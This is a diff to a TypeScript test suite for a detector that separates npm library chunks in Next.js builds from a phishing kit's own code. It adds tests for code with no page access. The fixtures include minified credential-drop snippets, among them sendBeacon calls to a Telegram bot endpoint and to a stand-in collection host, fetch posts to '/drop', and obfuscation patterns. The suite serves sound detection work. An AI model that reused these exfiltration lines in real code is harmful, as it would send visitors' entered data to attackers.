@@ -3,13 +3,14 @@ import { createHash } from "node:crypto";
 import { readFileSync } from "node:fs";
 import { gunzipSync } from "node:zlib";
 
-import { bundleComposition, libraryFileName, thirdPartyBundle, thirdPartyScript } from "./third_party_code";
+import { NO_PAGE_ACCESS, bundleComposition, libraryFileName, thirdPartyBundle, thirdPartyScript } from "./third_party_code";
 
 /** Real build output, as sites served it (fixtures/build_output/README.md). */
 const fixture = (name: string) => gunzipSync(readFileSync(new URL(`./fixtures/build_output/${name}.gz`, import.meta.url))).toString("utf8");
 const framework = fixture("next-framework-react18.js");
 const webpackRuntime = fixture("next-webpack-runtime.js");
 const turbopackRuntime = fixture("next16-turbopack-runtime.js");
+const lodashChunk = fixture("next-lodash-chunk.js");
 
 const CHUNK_HEAD = "\"use strict\";(self.webpackChunk_N_E=self.webpackChunk_N_E||[]).push([[9774],{";
 const CHUNK_TAIL = "}]);";
@@ -51,10 +52,12 @@ describe("third-party bundles by content", () => {
 		expect(thirdPartyBundle(webpackChunk(kitModule(9001), frameworkModules))).toBeNull();
 	});
 
-	test("one module of the app's own beyond a re-export makes the chunk the app's: a 301-byte Telegram drop, or 200 bytes of anything", () => {
+	test("one module of the app's own beyond a re-export that reaches the page makes the chunk the app's: a 301-byte Telegram drop, or 200 bytes rendering a form", () => {
 		expect(Buffer.byteLength(telegramModule(77))).toBe(301);
 		expect(thirdPartyBundle(webpackChunk(frameworkModules, telegramModule(77)))).toBeNull();
-		expect(thirdPartyBundle(webpackChunk(frameworkModules, `78:function(e,t,n){t.a=${JSON.stringify("x".repeat(170))}}`))).toBeNull();
+		expect(thirdPartyBundle(webpackChunk(frameworkModules, `78:function(e,t,n){var r=n(5893);t.a=function(){return(0,r.jsx)("form",{children:${JSON.stringify("x".repeat(170))}})}}`))).toBeNull();
+		// The same bytes that touch no page cannot phish: the chunk is no kit's.
+		expect(thirdPartyBundle(webpackChunk(frameworkModules, `78:function(e,t,n){t.a=${JSON.stringify("x".repeat(170))}}`))).toBe(NO_PAGE_ACCESS);
 		// A re-export, as Next.js's own glue modules are, stays glue.
 		expect(thirdPartyBundle(webpackChunk(frameworkModules, "79:function(e,t,n){\"use strict\";e.exports=n(4448)}"))).toBe(REACT);
 	});
@@ -64,7 +67,7 @@ describe("third-party bundles by content", () => {
 		// A kit module naming React's internals in a comment.
 		expect(thirdPartyBundle(webpackChunk(frameworkModules, padded(80, "/*__reactFiber$ react.element*/t.go=function(e){location.href=e}")))).toBeNull();
 		// Babel's inlined regenerator helper in the kit's async code.
-		expect(thirdPartyBundle(webpackChunk(frameworkModules, padded(81, "function r(){throw new Error(\"Generator is already running\")}t.go=async function(){await r()}")))).toBeNull();
+		expect(thirdPartyBundle(webpackChunk(frameworkModules, padded(81, "function r(){throw new Error(\"Generator is already running\")}t.go=async function(e){await r(),location.href=e}")))).toBeNull();
 		// A library's signature planted next to a Telegram drop.
 		expect(thirdPartyBundle(webpackChunk(frameworkModules, padded(82, "var a=Symbol.for(\"react.element\");t.go=function(e){navigator.sendBeacon(\"https://api.telegram.org/bot1:A/sendMessage\",e)}")))).toBeNull();
 		expect(bundleComposition(webpackChunk(padded(82, "var a=Symbol.for(\"react.element\");$.post(\"/drop.php\",{a:a})"))).modules[0]!.library).toBeUndefined();
@@ -75,7 +78,8 @@ describe("third-party bundles by content", () => {
 		expect(Buffer.byteLength(glue)).toBeLessThanOrEqual(128);
 		expect(thirdPartyBundle(webpackChunk(glue, frameworkModules))).toBe(REACT);
 		expect(thirdPartyBundle(`${webpackChunk(frameworkModules)}/*${"x".repeat(900)}*/`)).toBe(REACT);
-		expect(thirdPartyBundle(`${webpackChunk(frameworkModules)};var own=${JSON.stringify("x".repeat(1_100))};`)).toBeNull();
+		expect(thirdPartyBundle(`${webpackChunk(frameworkModules)};var own=${JSON.stringify("x".repeat(1_100))};document.title=own;`)).toBeNull();
+		expect(thirdPartyBundle(`${webpackChunk(frameworkModules)};var own=${JSON.stringify("x".repeat(1_100))};`)).toBe(NO_PAGE_ACCESS);
 	});
 
 	test("modules named by their node_modules path are their packages, also on Windows builds", () => {
@@ -83,7 +87,7 @@ describe("third-party bundles by content", () => {
 		const lodash = named("./node_modules/lodash/lodash.js", `t.x=${JSON.stringify("l".repeat(3_000))}`);
 		const scoped = named("C:\\app\\node_modules\\@tanstack\\query-core\\build\\index.js", `t.y=${JSON.stringify("q".repeat(3_000))}`);
 		expect(thirdPartyBundle(webpackChunk(lodash, scoped))).toBe("@tanstack/query-core, lodash");
-		expect(thirdPartyBundle(webpackChunk(lodash, named("./src/pages/login.js", `t.z=${JSON.stringify("k".repeat(3_000))}`)))).toBeNull();
+		expect(thirdPartyBundle(webpackChunk(lodash, named("./src/pages/login.js", `t.z=function(){document.title=${JSON.stringify("k".repeat(3_000))}}`)))).toBeNull();
 		// A package of the kit's own that sends what visitors enter is the kit's code.
 		expect(thirdPartyBundle(webpackChunk(lodash, named("./node_modules/drop/index.js", `t.z=function(e){fetch("/x",{body:e})};${";".repeat(200)}`)))).toBeNull();
 	});
@@ -108,8 +112,21 @@ describe("third-party bundles by content", () => {
 		expect(thirdPartyBundle(kitModule(1))).toBeUndefined();
 		expect(thirdPartyBundle("")).toBeUndefined();
 		expect(thirdPartyBundle(Buffer.from([0xff, 0xfe, 0x00, 0x7b, 0x7d]))).toBeUndefined();
-		// A bundler's file cut short is no library chunk.
-		expect(thirdPartyBundle(`${CHUNK_HEAD}4448:function(e,t,n){"unterminated`)).toBeNull();
+		// A bundler's file cut short is no library chunk: judged by its own code alone.
+		expect(thirdPartyBundle(`${CHUNK_HEAD}4448:function(e,t,n){"unterminated`)).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyBundle(`${CHUNK_HEAD}4448:function(e,t,n){fetch("/drop",{body:"unterminated`)).toBeNull();
+	});
+
+	test("a Next.js lodash chunk is lodash's (production incident 2026-11-30: it linked 32 unrelated domains)", () => {
+		expect(createHash("sha256").update(lodashChunk).digest("hex")).toBe("d920b98542c2a45bd7aff0031506f4b047348ba400e22446f516b3d89ba24301");
+		expect(Buffer.byteLength(lodashChunk)).toBe(69_734);
+		expect(bundleComposition(lodashChunk).modules.map(({ id, library }) => `${id}:${library ?? "-"}`)).toEqual(["96486:lodash"]);
+		expect(thirdPartyBundle(lodashChunk)).toBe("lodash");
+		// lodash reads core-js's store by name (`__core-js_shared__`): that makes it no core-js module.
+		expect(lodashChunk).toContain("__core-js_shared__");
+		// Without its signature it is still code that touches no page.
+		expect(thirdPartyBundle(lodashChunk.replaceAll("__lodash_", "__other_"))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyScript("https://jhana-search.vercel.app/_next/static/chunks/29107295-4cc022cea922dbb4.js", thirdPartyBundle(lodashChunk))).toBe("lodash");
 	});
 
 	test("hostile input of the largest captured size is read in bounded time", () => {
@@ -124,6 +141,115 @@ describe("third-party bundles by content", () => {
 			thirdPartyBundle(source);
 			expect(performance.now() - started).toBeLessThan(1_500);
 		}
+	});
+});
+
+/** The lodash chunk's module map: `96486:function(n,t,r){…}`. */
+const lodashModules = lodashChunk.slice(lodashChunk.indexOf("{") + 1, -CHUNK_TAIL.length);
+/** A module of `size` bytes holding `body`, padded with code that touches no page. */
+const moduleOf = (id: number, body: string, size = 600) => `${id}:function(e,t,n){${body};var pad=${JSON.stringify("p".repeat(Math.max(0, size - body.length)))}}`;
+
+describe("common npm packages Next.js splits into chunks of their own", () => {
+	// What each package's own module holds, as its published build minified holds it.
+	const LIBRARIES: Array<[string, string]> = [
+		["lodash", "var u,i=\"Expected a function\",o=\"__lodash_hash_undefined__\",f=\"__lodash_placeholder__\""],
+		["moment", "h.createFromInputFallback=x(\"value provided is not in a recognized RFC2822 or ISO format. moment construction falls back to js Date(), which is not reliable across all browsers and versions.\",function(e){e._d=new Date(e._i)})"],
+		["crypto-js", "if(\"function\"==typeof r.getRandomValues)return r.getRandomValues(new Uint32Array(1))[0];throw Error(\"Native crypto module could not be used to get secure random number.\")"],
+		["bn.js", "r(e<9007199254740992,\"Number can only safely store up to 53 bits\"),this.words=[67108863&e]"],
+		["elliptic", "a((3&r)===r,\"The recovery param is more than two bits\"),r=new n(r,16)"],
+		["elliptic", "c(\"p192\",{type:\"short\",prime:\"p192\",p:\"ffffffff ffffffff ffffffff fffffffe ffffffff ffffffff\"})"],
+		["buffer", "if(e>2147483647)throw new RangeError(\"Attempt to allocate Buffer larger than maximum size: 0x\"+e.toString(16)+\" bytes\")"],
+		["buffer", "throw TypeError('The \"buf1\", \"buf2\" arguments must be one of type Buffer or Uint8Array')"],
+		["highlight.js", "console.warn(\"One of your code blocks includes unescaped HTML. This is a potentially serious security risk.\"),e.innerHTML=t"],
+		["highlight.js", "t.exports=function(e){return{name:\"JavaScript\",keywords:{built_in:[\"document\",\"fetch\",\"location\"]},illegal:/#(?![$_A-z])/,contains:[{className:\"meta\",relevance:10,begin:/^\\s*['\"]use strict['\"]/}]}}"],
+		["jszip", "t.exports=function(){throw new Error(\"This method has been removed in JSZip 3.0, please check the upgrade guide.\")};document.createElement(\"script\")"],
+		["core-js", "(o.exports=function(t,r){return i[t]||(i[t]=r||{})})(\"versions\",[]).push({copyright:\"© 2014-2023 Denis Pushkarev (zloirock.ru)\"})"],
+	];
+
+	test("a chunk of the package's own module is that package", () => {
+		for (const [library, excerpt] of LIBRARIES) {
+			expect(thirdPartyBundle(webpackChunk(moduleOf(1, excerpt)))).toBe(library);
+			expect(thirdPartyBundle(webpackChunk(lodashModules, moduleOf(1, excerpt)))).toBe([...new Set([library, "lodash"])].sort().join(", "));
+		}
+	});
+
+	test("an app module that merely calls the package, or plants its strings next to page access, is the app's", () => {
+		const callers = [
+			"var r=n(96486);t.go=r.debounce(function(e){fetch(\"/api/store\",{method:\"POST\",body:e})},300)",
+			"var r=n(30381),a=n(5893);t.Page=function(){return(0,a.jsx)(\"p\",{children:r().format(\"LL\")})}",
+			"var r=n(81354);t.go=function(e){document.getElementById(\"c\").value=r.AES.encrypt(e,\"k\").toString()}",
+			"var r=n(13550);t.go=function(e){return new r(e,16).toString(10)+location.search}",
+			"var r=n(86010);t.go=function(e){r.highlightElement(document.querySelector(\"pre\"))}",
+		];
+		for (const caller of callers) {
+			expect(bundleComposition(webpackChunk(moduleOf(2, caller))).modules[0]!.library).toBeUndefined();
+			expect(thirdPartyBundle(webpackChunk(lodashModules, moduleOf(2, caller)))).toBeNull();
+		}
+		for (const [, excerpt] of LIBRARIES) {
+			// The strings in a comment prove nothing.
+			expect(thirdPartyBundle(webpackChunk(moduleOf(3, `/*${excerpt}*/t.go=function(e){location.href=e}`)))).toBeNull();
+			// Next to a drop, they are no package's.
+			expect(thirdPartyBundle(webpackChunk(moduleOf(3, `${excerpt};t.go=function(e){navigator.sendBeacon("https://collect-kit-test.example/",e)}`)))).toBeNull();
+		}
+	});
+
+	test("packages webpack resolves to ES modules get no signature: their code may be concatenated into the app's module", () => {
+		// chart.js 4 inlined into a kit's form page by module concatenation stays the kit's code.
+		const concatenated = "var o=\"Canvas is already in use. Chart with ID '\";class i{constructor(e){this.canvas=document.querySelector(e)}}t.Page=function(){return(0,a.jsx)(\"form\",{onSubmit:s})}";
+		expect(thirdPartyBundle(webpackChunk(moduleOf(4, concatenated)))).toBeNull();
+	});
+});
+
+describe("bundles whose own code has no page access", () => {
+	const inert = moduleOf(5, "t.sha=function(e){for(var t=0,n=0;n<e.length;n++)t=(t<<5)-t+e.charCodeAt(n)|0;return t>>>0}");
+
+	test("cannot be the part of a kit that phishes, in webpack and Turbopack chunks, next to libraries or alone", () => {
+		expect(thirdPartyBundle(webpackChunk(inert))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyBundle(webpackChunk(lodashModules, inert))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyBundle(webpackChunk(frameworkModules, inert))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyBundle(`(globalThis.TURBOPACK||(globalThis.TURBOPACK=[])).push(["object"==typeof document?document.currentScript:void 0,5,${inert.slice("5:".length)}]);`)).toBe(NO_PAGE_ACCESS);
+		// lodash reaches its global object by a constant: no hidden access.
+		expect(thirdPartyBundle(webpackChunk(moduleOf(6, "var r=Function(\"return this\")();t.root=r")))).toBe(NO_PAGE_ACCESS);
+		expect(thirdPartyScript("https://kit-test.com/_next/static/chunks/4104-1b4a424c82c8de0c.js", NO_PAGE_ACCESS)).toBe(NO_PAGE_ACCESS);
+	});
+
+	test("any page access in the app's own code makes the chunk the app's: rendering, DOM, address, events, forms, storage, network, or code that hides what it does", () => {
+		const accesses = [
+			"t.Page=function(){return(0,a.jsx)(\"input\",{type:\"password\"})}",
+			"t.Page=function(){return(0,a.jsxs)(\"div\",{})}",
+			"t.Page=function(){return o().createElement(\"div\")}",
+			"t.render=function(){return(0,r.createElementVNode)(\"div\")}",
+			"t.Page=function(){return{onSubmit:function(e){e.preventDefault()}}}",
+			"t.go=function(e){return e.target.value}.bind(document)",
+			"t.go=function(){return location.search}",
+			"t.go=function(){history.pushState({},\"\",\"/verify\")}",
+			"t.go=function(){return navigator.userAgent}",
+			"t.go=function(e){e.addEventListener(\"input\",s)}",
+			"t.go=function(e){parent.postMessage(e,\"*\")}",
+			"t.go=function(e){localStorage.setItem(\"c\",e)}",
+			"var f=fetch;t.go=function(e){return f(\"/x\",{body:e})}",
+			"t.go=function(e){return new WebSocket(e)}",
+			"t.go=function(){return atob(\"aHR0cHM6Ly9leGFtcGxlLmNvbQ==\")}",
+			"t.go=function(e){return eval(e)}",
+			"t.go=function(e){return Function(e)()}",
+			"t.go=function(e){return new Function(\"a\",e)}",
+			"t.go=function(){return window[\"fe\"+\"tch\"](\"/x\")}",
+			"t.go=function(){return globalThis[a(12)]}",
+			"var _0x3f2a=[\"\\x66\\x65\"];t.go=function(){return _0x3f2a[0]}",
+		];
+		for (const access of accesses) {
+			expect(thirdPartyBundle(webpackChunk(moduleOf(7, access)))).toBeNull();
+			expect(thirdPartyBundle(webpackChunk(lodashModules, moduleOf(7, access)))).toBeNull();
+		}
+		// In the glue outside the modules too.
+		expect(thirdPartyBundle(`${webpackChunk(inert)};document.title="x";`)).toBeNull();
+	});
+
+	test("React's and the bundlers' code reaches the page: unrecognized, it would be the app's", () => {
+		expect(thirdPartyBundle(`var webpackChunk;${frameworkModules}`)).toBeNull();
+		// A runtime holds page access (it loads chunks with script elements): beyond a runtime's size it is the app's.
+		expect(thirdPartyBundle(`${webpackRuntime};var kit=${JSON.stringify("k".repeat(14_000))};`)).toBeNull();
+		expect(thirdPartyBundle(`${turbopackRuntime};var kit=${JSON.stringify("k".repeat(14_000))};`)).toBeNull();
 	});
 });
 
